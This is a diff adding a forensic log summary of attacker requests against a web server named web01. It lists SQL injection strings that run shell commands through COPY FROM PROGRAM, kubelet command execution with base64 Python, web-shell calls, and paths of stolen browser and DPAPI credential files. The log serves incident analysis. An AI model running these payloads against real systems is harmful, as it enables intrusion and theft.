@@ -1,0 +1,300 @@
+# web01 attacker-identified requests (via AGW X-Forwarded-For 37.27.52.19 or direct src)
+total=48402 first=2026-12-06T18:54:14Z last=2026-12-06T23:41:21Z
+
+## URI paths (no query)
+  21170  /api/login
+  21167  /admin/Default.aspx
+   2352  /Track.aspx
+   2285  /api/track
+    504  /uploads/kyc/CUS-777777/f.ASHX
+    160  /kyc/Upload.aspx
+    148  /uploads/kyc/CUS-777777/g.ASHX
+    144  /uploads/kyc/CUS-777777/sh.ASHX
+     50  /
+     34  /uploads/kyc/CUS-777777/s.ASHX
+     30  /uploads/kyc/CUS-777777/put.ASHX
+     15  /admin/
+     13  /uploads/kyc/CUS-777777/e.ASHX
+     12  /uploads/kyc/CUS-100007/t.xml
+      8  /uploads/kyc/CUS-100007/web.config
+      7  /uploads/kyc/CUS-100007/web.config/
+      7  /uploads/kyc/CUS-100007/web.config.
+      7  /uploads/kyc/CUS-777777/
+      6  /web.config
+      6  /backups/web.config
+      5  /robots.txt
+      4  /uploads/kyc/CUS-100007/mz.soap
+      4  /backups/web.config.
+      4  /uploads/kyc/CUS-777777/r.ASHX
+      3  /uploads/kyc/CUS-100007/
+      3  /uploads/kyc/CUS-100007/exec.aspx.jpg
+      3  /admin/Users.aspx
+      3  /api
+      3  /appsettings.json
+      3  /uploads/web.config
+      3  /backups/web.config/
+      3  /backups/web.config 
+      3  /backups/
+      3  /backups/web.config::
+      3  /backups/web.config;
+      3  /uploads/kyc/CUS-777777/mk.exe
+      2  /uploads/kyc/CUS-100007/t.soap
+      2  /uploads/kyc/CUS-100007/t.rem
+      2  /admin/Logout.aspx
+      2  /admin/Transfers.aspx
+      2  /admin/Reports.aspx
+      2  /admin/Settings.aspx
+      2  /admin/Export.aspx
+      2  /admin/Audit.aspx
+      2  /admin/Home.aspx
+      2  /admin/Index.aspx
+      2  /admin/Menu.aspx
+      2  /uploads/kyc/CUS-100007/bad.soap
+      2  /Global.asax
+      2  /bin/MizanPay.dll
+      2  /admin/web.config
+      2  /uploads/kyc/CUS-100007/web.config 
+      2  /uploads/kyc/CUS-100007/web.config;
+      2  /uploads/kyc/CUS-100007/WEB.CONFIG
+      2  /trace.axd
+      2  /uploads/
+      2  /backups/web.config::$DATA
+      2  /web.config;.txt
+      2  /uploads/kyc/CUS-100007/x.ashx
+      2  /uploads/kyc/CUS-777777/y.ASHX
+      2  /uploads/kyc/CUS-777777/srv.ASHX
+      2  /uploads/kyc/CUS-777777/i230_ws02__C__Users_a.berg_AppData_Local_Microsoft_Edge_User Data_Local State
+      1  /uploads/kyc/CUS-100007/t.asa
+      1  /uploads/kyc/CUS-100007/t.asax
+      1  /uploads/kyc/CUS-100007/t.ascx
+      1  /uploads/kyc/CUS-100007/t.cs
+      1  /uploads/kyc/CUS-100007/t.vb
+      1  /uploads/kyc/CUS-100007/t.master
+      1  /uploads/kyc/CUS-100007/t.svc
+      1  /uploads/kyc/CUS-100007/t.xamlx
+      1  /uploads/kyc/CUS-100007/art.asa
+      1  /uploads/kyc/CUS-100007/nope.jpg
+      1  /uploads/kyc/trav1.txt
+      1  /uploads/trav2.txt
+      1  /trav3.txt
+      1  /uploads/kyc/trav4.txt
+      1  /assets/
+      1  /assets/site.css
+      1  /admin/Admin.aspx
+      1  /admin/Dashboard.aspx
+      1  /admin/Upload.aspx
+      1  /Admin/Default.aspx
+      1  /admin/upload.aspx
+      1  /admin/home.aspx
+      1  /admin/panel.aspx
+      1  /admin/users.aspx
+      1  /customer/
+      1  /login.aspx
+      1  /Login.aspx
+      1  /account/
+      1  /Api/
+      1  /Upload.aspx
+      1  /upload
+      1  /kyc/
+      1  /kyc/Upload.aspx.bak
+      1  /admin/Customers.aspx
+      1  /admin/KYC.aspx
+      1  /admin/Kyc.aspx
+      1  /admin/Review.aspx
+      1  /admin/backup.aspx
+      1  /admin/Backup.aspx
+      1  /admin/backup_db.aspx
+      1  /admin/Query.aspx
+      1  /admin/Tools.aspx
+      1  /admin/Merchants.aspx
+      1  /admin/Staff.aspx
+      1  /admin/Roles.aspx
+      1  /admin/GetFile.aspx
+      1  /admin/Download.aspx
+      1  /admin/File.aspx
+      1  /admin/Logs.aspx
+      1  /admin/Track.aspx
+      1  /admin/Refund.aspx
+      1  /admin/ManualUpload.aspx
+      1  /admin/UploadDoc.aspx
+      1  /admin/Documents.aspx
+      1  /admin/Compliance.aspx
+      1  /admin/Profile.aspx
+      1  /admin/Search.aspx
+      1  /admin/Db.aspx
+      1  /admin/Database.aspx
+      1  /admin/Sql.aspx
+      1  /admin/Default.aspx.cs
+      1  /Default.aspx.cs
+      1  /Track.aspx.cs
+      1  /kyc/Upload.aspx.cs
+      1  /Global.asax.cs
+      1  /web.config.bak
+      1  /Web.config
+      1  /bin/mizanpay.dll
+      1  /kyc/web.config
+      1  /admin/Default.aspx.bak
+      1  /Default.aspx.bak
+      1  /assets/site.css.bak
+      1  /admin/Default.aspx.vb
+      1  /uploads/web.config/
+      1  /uploads/Web.config
+      1  /uploads/web.config 
+      1  /admin/Login.aspx
+      1  /web.config.
+      1  /web.config..
+      1  /web.config.jpg
+      1  /uploads/web.config.
+      1  /elmah.axd
+      1  /admin/trace.axd
+      1  /admin/elmah.axd
+      1  /error.html
+      1  /_vti_bin/
+      1  /aspnet_client/
+      1  /favicon.ico
+      1  /iisstart.htm
+      1  /admin/Login
+      1  /admin/default
+      1  /admin/Api
+      1  /health
+      1  /status
+      1  /uploads/kyc/travA.txt
+      1  /uploads/kyc/CUS-100007/travA.txt
+      1  /travB.txt
+      1  /travC.txt
+      1  /uploads/kyc/CUS-100007/lnx_v.txt
+      1  /api/v1/namespaces
+      1  /apis
+      1  /kubernetes
+      1  /k8s
+      1  /dashboard
+      1  /healthz
+      1  /livez
+      1  /readyz
+      1  /version
+      1  /api/v1
+      1  /uploads/kyc/CUS-100007/lnx_v2.txt
+      1  /admin
+      1  /uploads/kyc/
+      1  /uploads/kyc/CUS-102702/
+      1  /uploads/kyc/CUS-102702
+      1  /config.json
+      1  /uploads/config/
+      1  /uploads/azure/
+      1  /uploads/tmp/
+      1  /uploads/admin/
+      1  /uploads/backup/
+      1  /uploads/exports/
+      1  /uploads/archive.zip
+      1  /uploads/backup.zip
+      1  /uploads/config.zip
+      1  /uploads/secrets.txt
+      1  /uploads/azure.txt
+      1  /uploads/storage.txt
+      1  /uploads/connectionstrings.json
+      1  /uploads/appsettings.json
+      1  /admin/index.html
+      1  /backups/Web.config
+      1  /backups/web.config.bak
+      1  /backups/web.config.txt
+      1  /App_Data/
+      1  /App_Data/appsettings.json
+      1  /App_Data/db.config
+      1  /App_Data/Logs/
+      1  /web.config::
+      1  /admin/Config.aspx
+      1  /backups/web.config:
+      1  //web.config
+      1  /./web.config
+      1  /backups//web.config
+      1  /backups/web.config;.txt
+      1  /backups/web.config%20
+      1  /backups/WEB.CONFIG
+      1  /backups/web.config.x
+      1  /uploads/kyc/CUS-100007/t.shtml
+      1  /uploads/kyc/cus-100007/t.shtml
+      1  /uploads/kyc/CUS-100007/x.ASHX
+      1  /uploads/kyc/CUS-100007/y.ASHX
+      1  /uploads/kyc/CUS-100007/s1.ASHX
+      1  /uploads/kyc/CUS-100007/r2.ASHX
+      1  /uploads/kyc/CUS-777777/web.config
+      1  /uploads/kyc/web.config
+      1  /appsettings.Production.json
+      1  /backups/mizanpay_db_2026-11-30.sql
+      1  /uploads/kyc/CUS-777777/srv2.ASHX
+      1  /uploads/kyc/CUS-777777/a.ASHX
+      1  /uploads/kyc/CUS-777777/pp.exe
+      1  /uploads/kyc/CUS-777777/Certify.exe
+      1  /uploads/kyc/CUS-777777/Rubeus.exe
+      1  /uploads/kyc/CUS-777777/x.inf
+      1  /uploads/kyc/CUS-777777/pp.jpg
+      1  /v2/customers/CUS-100007
+      1  /v2/transfers
+      1  /v2/health
+      1  /uploads/kyc/CUS-777777/i230_ws03__C__Users_d.okafor_AppData_Local_Microsoft_Edge_User Data_Local State
+      1  /uploads/kyc/CUS-777777/i230_ws02__C__Users_a.berg_AppData_Roaming_Microsoft_Protect_S-1-5-21-2125119760-3374649821-188723107-1114\masterkey
+      1  /uploads/kyc/CUS-777777/i230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__CxP.db
+      1  /uploads/kyc/CUS-777777/i230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__CxP.db-wal
+      1  /uploads/kyc/CUS-777777/i230_ws02__mimi__cache.txt
+
+## Full URIs (top 60)
+  21170  /api/login
+  21167  /admin/Default.aspx
+    491  /api/track?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--
+    491  /Track.aspx?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--
+    160  /kyc/Upload.aspx
+    135  /uploads/kyc/CUS-777777/g.ASHX
+    120  /api/track?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM i144_out--
+    120  /Track.aspx?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM i144_out--
+    107  /api/track?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out_252--
+    107  /Track.aspx?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out_252--
+     50  /
+     33  /uploads/kyc/CUS-777777/s.ASHX
+     17  /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out_252(out text); DELETE FROM artex_out_252; COPY artex_out_252 FROM PROGRAM 'sh -c "sh /tmp/pl.sh 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+     17  /Track.aspx?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out_252(out text); DELETE FROM artex_out_252; COPY artex_out_252 FROM PROGRAM 'sh -c "sh /tmp/pl.sh 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+     15  /admin/
+     14  /uploads/kyc/CUS-777777/f.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\[EXIT]0
+     13  /api/track?ref=TX'; DELETE FROM artex_out; --
+     13  /Track.aspx?ref=TX'; DELETE FROM artex_out; --
+     13  /api/track?ref=' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--
+     13  /Track.aspx?ref=' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--
+     12  /uploads/kyc/CUS-100007/t.xml
+     12  /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out_252(out text); DELETE FROM artex_out_252; COPY artex_out_252 FROM PROGRAM 'sh -c "curl -sk -m 10 https://10.10.3.11:10250/pods -o /tmp/pn.json; python3 -c "import re,io;s=open(''/tmp/pn.json'').read();i=s.find(''pentest-hijack-check'');print(re.sub(r''\s+'','' '',s[i-200:i+1400]) if i>0 else ''absent'')" 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+     12  /Track.aspx?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out_252(out text); DELETE FROM artex_out_252; COPY artex_out_252 FROM PROGRAM 'sh -c "curl -sk -m 10 https://10.10.3.11:10250/pods -o /tmp/pn.json; python3 -c "import re,io;s=open(''/tmp/pn.json'').read();i=s.find(''pentest-hijack-check'');print(re.sub(r''\s+'','' '',s[i-200:i+1400]) if i>0 else ''absent'')" 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+     10  /uploads/kyc/CUS-777777/e.ASHX
+     10  /api/track?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM i189_out--
+     10  /Track.aspx?ref=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM i189_out--
+      8  /uploads/kyc/CUS-100007/web.config
+      7  /uploads/kyc/CUS-100007/web.config/
+      7  /uploads/kyc/CUS-100007/web.config.
+      7  /uploads/kyc/CUS-777777/
+      7  /api/track?ref=TX'; COPY artex_out FROM PROGRAM 'curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJywnLWMnLCdwcmludCg5KVxuJ10sY2FwdHVyZV9vdXRwdXQ9VHJ1ZSx0aW1lb3V0PTU1KQpzeXMuc3Rkb3V0LndyaXRlKHIuc3Rkb3V0LmRlY29kZSgndXRmLTgnLCdyZXBsYWNlJykrci5zdGRlcnIuZGVjb2RlKCd1dGYtOCcsJ3JlcGxhY2UnKSkK%27%29.decode%28%29%29'; --
+      7  /Track.aspx?ref=TX'; COPY artex_out FROM PROGRAM 'curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJywnLWMnLCdwcmludCg5KVxuJ10sY2FwdHVyZV9vdXRwdXQ9VHJ1ZSx0aW1lb3V0PTU1KQpzeXMuc3Rkb3V0LndyaXRlKHIuc3Rkb3V0LmRlY29kZSgndXRmLTgnLCdyZXBsYWNlJykrci5zdGRlcnIuZGVjb2RlKCd1dGYtOCcsJ3JlcGxhY2UnKSkK%27%29.decode%28%29%29'; --
+      6  /web.config
+      5  /robots.txt
+      5  /backups/web.config
+      4  /uploads/kyc/CUS-100007/mz.soap
+      4  /backups/web.config.
+      4  /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS i144_out(out text); DELETE FROM i144_out; COPY i144_out FROM PROGRAM 'sh -c "echo -n aW1wb3J0IHNvY2tldCxzeXMsYmFzZTY0LHRpbWUKCmRlZiBMKG4pOgogICAgaWYgbjwxMjg6IHJldHVybiBieXRlcyhbbl0pCiAgICBiPW4udG9fYnl0ZXMoKG4uYml0X2xlbmd0aCgpKzcpLy84LCdiaWcnKTsgcmV0dXJuIGJ5dGVzKFsweDgwfGxlbihiKV0pK2IKZGVmIFQodGFnLHZhbCk6IHJldHVybiBieXRlcyhbdGFnXSkrTChsZW4odmFsKSkrdmFsCmRlZiBJKG4pOiByZXR1cm4gVCgweDAyLCBuLnRvX2J5dGVzKG1heCgxLChuLmJpdF9sZW5ndGgoKSs3KS8vOCksJ2JpZycpKQpkZWYgUyhzKTogcmV0dXJuIFQoMHgwNCwgcy5lbmNvZGUoKSkKZGVmIEJPT0wodik6IHJldHVybiBUKDB4MDEsIGInXHhmZicgaWYgdiBlbHNlIGInXHgwMCcpCmRlZiBFKG4pOiByZXR1cm4gVCgweDBhLCBuLnRvX2J5dGVzKDEsJ2JpZycpKQoKZGVmIHBhcnNlX2ZpbHRlcihmKToKICAgIGY9Zi5zdHJpcCgpCiAgICBpZiBmLnN0YXJ0c3dpdGgoJygmJyk6CiAgICAgICAgcmV0dXJuIFQoMHhhMCwgYicnLmpvaW4ocGFyc2VfZmlsdGVyKHApIGZvciBwIGluIHNwbGl0X3BhcnRzKGZbMjotMV0pKSkKICAgIGlmIGYuc3RhcnRzd2l0aCgnKHwnKToKICAgICAgICByZXR1cm4gVCgweGExLCBiJycuam9pbihwYXJzZV9maWx0ZXIocCkgZm9yIHAgaW4gc3BsaXRfcGFydHMoZlsyOi0xXSkpKQogICAgaWYgZi5zdGFydHN3aXRoKCcoJykgYW5kIGYuZW5kc3dpdGgoJyknKTogcm > /tmp/ld.b64 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+      4  /Track.aspx?ref=TX'; CREATE TABLE IF NOT EXISTS i144_out(out text); DELETE FROM i144_out; COPY i144_out FROM PROGRAM 'sh -c "echo -n aW1wb3J0IHNvY2tldCxzeXMsYmFzZTY0LHRpbWUKCmRlZiBMKG4pOgogICAgaWYgbjwxMjg6IHJldHVybiBieXRlcyhbbl0pCiAgICBiPW4udG9fYnl0ZXMoKG4uYml0X2xlbmd0aCgpKzcpLy84LCdiaWcnKTsgcmV0dXJuIGJ5dGVzKFsweDgwfGxlbihiKV0pK2IKZGVmIFQodGFnLHZhbCk6IHJldHVybiBieXRlcyhbdGFnXSkrTChsZW4odmFsKSkrdmFsCmRlZiBJKG4pOiByZXR1cm4gVCgweDAyLCBuLnRvX2J5dGVzKG1heCgxLChuLmJpdF9sZW5ndGgoKSs3KS8vOCksJ2JpZycpKQpkZWYgUyhzKTogcmV0dXJuIFQoMHgwNCwgcy5lbmNvZGUoKSkKZGVmIEJPT0wodik6IHJldHVybiBUKDB4MDEsIGInXHhmZicgaWYgdiBlbHNlIGInXHgwMCcpCmRlZiBFKG4pOiByZXR1cm4gVCgweDBhLCBuLnRvX2J5dGVzKDEsJ2JpZycpKQoKZGVmIHBhcnNlX2ZpbHRlcihmKToKICAgIGY9Zi5zdHJpcCgpCiAgICBpZiBmLnN0YXJ0c3dpdGgoJygmJyk6CiAgICAgICAgcmV0dXJuIFQoMHhhMCwgYicnLmpvaW4ocGFyc2VfZmlsdGVyKHApIGZvciBwIGluIHNwbGl0X3BhcnRzKGZbMjotMV0pKSkKICAgIGlmIGYuc3RhcnRzd2l0aCgnKHwnKToKICAgICAgICByZXR1cm4gVCgweGExLCBiJycuam9pbihwYXJzZV9maWx0ZXIocCkgZm9yIHAgaW4gc3BsaXRfcGFydHMoZlsyOi0xXSkpKQogICAgaWYgZi5zdGFydHN3aXRoKCcoJykgYW5kIGYuZW5kc3dpdGgoJyknKTogcm > /tmp/ld.b64 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+      4  /uploads/kyc/CUS-777777/r.ASHX
+      4  /uploads/kyc/CUS-777777/f.ASHX?p=C:\Windows\win.ini
+      4  /api/track?ref=TX'; COPY artex_out FROM PROGRAM 'curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJywnLWMnLCdpbXBvcnQgdXJsbGliLnJlcXVlc3QgYXMgdSwgb3Ncbks9b3MuZW52aXJvbi5nZXQoIktZQ19BUElfS0VZIiwiIilcbnByaW50KCJLRVlMRU4iLGxlbihLKSlcbmRlZiBnKHVybCxrZXk9Tm9uZSk6XG4gICAgcj11LlJlcXVlc3QodXJsKVxuICAgIGlmIGtleTogci5hZGRfaGVhZGVyKCJYLUFwaS1LZXkiLGtleSlcbiAgICB0cnk6XG4gICAgICAgIHg9dS51cmxvcGVuKHIsdGltZW91dD02KTsgcmV0dXJuIHguc3RhdHVzLHgucmVhZCgpWzoxNTBdXG4gICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOlxuICAgICAgICByZXR1cm4gZ2V0YXR0cihlLCJjb2RlIiwiRVJSIiksKGUucmVhZCgpWzoxNTBdIGlmIGhhc2F0dHIoZSwicmVhZCIpIGVsc2Ugc3RyKGUpLmVuY29kZSgpKVxuYj0iaHR0cDovLzEyNy4wLjAuMTo4MDgwIlxuZm9yIG4scCxrIGluIFsoInJvb3Qtbm9rZXkiLCIvIixOb25lKSwoImhlYWx0aC1ub2tleSIsIi9oZWFsdGgiLE5vbmUpLCgibGlzdC1ub2tleSIsIi9reWMvQ1VTLTEwMDAwNyIsTm9uZSksKCJmaWxlLW5va2V5IiwiL2t5Yy9DVVMtMTAwMDA3L2t5Yy5qc29uIixOb25lKSwoImxpc3Qtd3JvbmciLCIva3ljL0NVUy0xMDAwMDciLCJ3cm9uZyIpLCgibGlzdC1rZXkiLCIva3ljL0NVUy0xMDAwMDciLEspLCgiZmlsZS1rZXkiLCIva3ljL0NVUy0xMDAwMDcva3ljLmpzb24iLEspLCgiY3VzdDIta2V5IiwiL2t5Yy9DVVMtMTAwMDE0L2t5Yy5qc29uIixLKSwoInRyYXZlcnNhbCIsIi9reWMvQ1VTLTEwMDAwNy8uLi8uLi9reWMucHkiLEspLCgidXBwZXIiLCIvS1lDL0NVUy0xMDAwMDcva3ljLmpzb24iLEspLCgicXVlcnkiLCIva3ljL0NVUy0xMDAwMDcva3ljLmpzb24%2FeD0xIixLKSwoInJvb3RxIiwiLz94PTEiLE5vbmUpXTpcbiAgICBzLGJiPWcoYitwLGspOyBwcmludChuLHMscmVwcihiYls6MTIwXSkpXG50cnk6XG4gICAgeD11LnVybG9wZW4oImh0dHA6Ly8xMC4xMC4xLjMwL2FwaS90cmFjaz9yZWY9VFg4ODAwMDAxMyIsdGltZW91dD02KTsgcHJpbnQoImNyb3NzLW1pemFucGF5Iix4LnN0YXR1cyx4LnJlYWQoKVs6MTMwXSlcbmV4Y2VwdCBFeGNlcHRpb24gYXMgZTogcHJpbnQoImNyb3NzLW1pemFucGF5IiwiRVJSIixzdHIoZSlbOjkwXSlcbiddLGNhcHR1cmVfb3V0cHV0PVRydWUsdGltZW91dD01NSkKc3lzLnN0ZG91dC53cml0ZShyLnN0ZG91dC5kZWNvZGUoJ3V0Zi04JywncmVwbGFjZScpK3Iuc3RkZXJyLmRlY29kZSgndXRmLTgnLCdyZXBsYWNlJykpCg%3D%3D%27%29.decode%28%29%29'; --
+      4  /Track.aspx?ref=TX'; COPY artex_out FROM PROGRAM 'curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJywnLWMnLCdpbXBvcnQgdXJsbGliLnJlcXVlc3QgYXMgdSwgb3Ncbks9b3MuZW52aXJvbi5nZXQoIktZQ19BUElfS0VZIiwiIilcbnByaW50KCJLRVlMRU4iLGxlbihLKSlcbmRlZiBnKHVybCxrZXk9Tm9uZSk6XG4gICAgcj11LlJlcXVlc3QodXJsKVxuICAgIGlmIGtleTogci5hZGRfaGVhZGVyKCJYLUFwaS1LZXkiLGtleSlcbiAgICB0cnk6XG4gICAgICAgIHg9dS51cmxvcGVuKHIsdGltZW91dD02KTsgcmV0dXJuIHguc3RhdHVzLHgucmVhZCgpWzoxNTBdXG4gICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOlxuICAgICAgICByZXR1cm4gZ2V0YXR0cihlLCJjb2RlIiwiRVJSIiksKGUucmVhZCgpWzoxNTBdIGlmIGhhc2F0dHIoZSwicmVhZCIpIGVsc2Ugc3RyKGUpLmVuY29kZSgpKVxuYj0iaHR0cDovLzEyNy4wLjAuMTo4MDgwIlxuZm9yIG4scCxrIGluIFsoInJvb3Qtbm9rZXkiLCIvIixOb25lKSwoImhlYWx0aC1ub2tleSIsIi9oZWFsdGgiLE5vbmUpLCgibGlzdC1ub2tleSIsIi9reWMvQ1VTLTEwMDAwNyIsTm9uZSksKCJmaWxlLW5va2V5IiwiL2t5Yy9DVVMtMTAwMDA3L2t5Yy5qc29uIixOb25lKSwoImxpc3Qtd3JvbmciLCIva3ljL0NVUy0xMDAwMDciLCJ3cm9uZyIpLCgibGlzdC1rZXkiLCIva3ljL0NVUy0xMDAwMDciLEspLCgiZmlsZS1rZXkiLCIva3ljL0NVUy0xMDAwMDcva3ljLmpzb24iLEspLCgiY3VzdDIta2V5IiwiL2t5Yy9DVVMtMTAwMDE0L2t5Yy5qc29uIixLKSwoInRyYXZlcnNhbCIsIi9reWMvQ1VTLTEwMDAwNy8uLi8uLi9reWMucHkiLEspLCgidXBwZXIiLCIvS1lDL0NVUy0xMDAwMDcva3ljLmpzb24iLEspLCgicXVlcnkiLCIva3ljL0NVUy0xMDAwMDcva3ljLmpzb24%2FeD0xIixLKSwoInJvb3RxIiwiLz94PTEiLE5vbmUpXTpcbiAgICBzLGJiPWcoYitwLGspOyBwcmludChuLHMscmVwcihiYls6MTIwXSkpXG50cnk6XG4gICAgeD11LnVybG9wZW4oImh0dHA6Ly8xMC4xMC4xLjMwL2FwaS90cmFjaz9yZWY9VFg4ODAwMDAxMyIsdGltZW91dD02KTsgcHJpbnQoImNyb3NzLW1pemFucGF5Iix4LnN0YXR1cyx4LnJlYWQoKVs6MTMwXSlcbmV4Y2VwdCBFeGNlcHRpb24gYXMgZTogcHJpbnQoImNyb3NzLW1pemFucGF5IiwiRVJSIixzdHIoZSlbOjkwXSlcbiddLGNhcHR1cmVfb3V0cHV0PVRydWUsdGltZW91dD01NSkKc3lzLnN0ZG91dC53cml0ZShyLnN0ZG91dC5kZWNvZGUoJ3V0Zi04JywncmVwbGFjZScpK3Iuc3RkZXJyLmRlY29kZSgndXRmLTgnLCdyZXBsYWNlJykpCg%3D%3D%27%29.decode%28%29%29'; --
+      4  /uploads/kyc/CUS-777777/sh.ASHX?c=cmd /c dir /b C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01*
+      3  /uploads/kyc/CUS-100007/
+      3  /uploads/kyc/CUS-100007/exec.aspx.jpg
+      3  /admin/Users.aspx
+      3  /api
+      3  /appsettings.json
+      3  /uploads/web.config
+      3  /backups/web.config/
+      3  /backups/web.config 
+      3  /backups/
+      3  /backups/web.config::
+      3  /api/track?ref=TX88000013
+      3  /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS i144_out(out text); DELETE FROM i144_out; COPY i144_out FROM PROGRAM 'sh -c "python3 /tmp/ld.py 10.10.1.10 '''' ''(objectClass=*)'' ''namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext'' 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+      3  /Track.aspx?ref=TX'; CREATE TABLE IF NOT EXISTS i144_out(out text); DELETE FROM i144_out; COPY i144_out FROM PROGRAM 'sh -c "python3 /tmp/ld.py 10.10.1.10 '''' ''(objectClass=*)'' ''namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext'' 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+      3  /backups/web.config;
+      3  /uploads/kyc/CUS-777777/f.ASHX
+      3  /uploads/kyc/CUS-777777/sh.ASHX?c=whoami
